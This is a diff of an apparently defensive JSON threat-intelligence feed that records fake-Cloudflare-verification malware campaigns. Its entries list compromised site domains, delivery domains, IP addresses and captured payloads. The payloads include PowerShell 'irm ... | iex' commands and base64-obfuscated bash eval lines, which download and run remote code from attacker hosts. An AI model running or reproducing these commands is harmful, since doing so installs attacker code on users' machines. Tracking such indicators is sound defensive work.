@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "tynordesigner.free.nf",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "185.27.134.149"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29947145",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_ba86=52ed46;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8wMGNjMWY3ZmVkODM4ZmI2MTVmMDBjZTdmZWUyNGIyOTg4MDg2NTlhNTYxNWI1ZjJmOWZhMWQzYmU3ZmQ0N2Y5Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxg9jdky02g90omlqiolh1ub",
+    "ScannedAt": "2026-12-09T15:08:26.464000+00:00"
+  },
+  {
     "UrlDomain": "nosaraanimalcare.org",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -849,113 +869,5 @@
     ],
     "ReportId": "cmxewes7c06nd0omll7reavod",
     "ScannedAt": "2026-12-08T16:13:10.887000+00:00"
-  },
-  {
-    "UrlDomain": "truenorthbox.uk",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/bf853bff1f998675"
-    ],
-    "IP": [
-      "160.153.0.137"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29945726",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/bf853bff1f998675"
-    ],
-    "ReportId": "cmxeuu4en06ih0omlaaamp4he",
-    "ScannedAt": "2026-12-08T15:29:07.346000+00:00"
-  },
-  {
-    "UrlDomain": "tickettossersclub.ca",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/66d317bee399dadd"
-    ],
-    "IP": [
-      "160.153.0.82"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/66d317bee399dadd"
-    ],
-    "ReportId": "cmxeuqzvj06gt0omllnamkvlh",
-    "ScannedAt": "2026-12-08T15:26:41.519000+00:00"
-  },
-  {
-    "UrlDomain": "www.joelsview.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "http://timelevel12.com/big"
-    ],
-    "IP": [
-      "45.63.35.131"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945723",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "_35fa=21bf0be90a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9iZDQ0MGIxNGZmODBiY2RiOWEyNzAzNDdiNDYwNjM1MWI2MTcxNDE3NWE2NWI1MjU4ZTM5ODAxYjgxMGVkMDQyJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxeuqb4s06g80omlz7j62m7b",
-    "ScannedAt": "2026-12-08T15:26:09.438000+00:00"
-  },
-  {
-    "UrlDomain": "dowonsystems.co.kr",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/c7849b8bc99aae6a"
-    ],
-    "IP": [
-      "45.55.39.119"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/c7849b8bc99aae6a"
-    ],
-    "ReportId": "cmxeupro906f30omljosgkd4q",
-    "ScannedAt": "2026-12-08T15:25:44.203000+00:00"
-  },
-  {
-    "UrlDomain": "ramadan.quranurdu.com",
-    "DeliveryUrl": [
-      "cloudflare-verlfy.com"
-    ],
-    "PayloadUrl": [
-      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
-    ],
-    "IP": [
-      "159.69.90.79"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cloudflare-verlfy.com/8pchkbdes5/467c2928024c4333"
-    ],
-    "ReportId": "cmxetveab06dn0omlr4u1hs4d",
-    "ScannedAt": "2026-12-08T15:02:07.198000+00:00"
   }
 ]
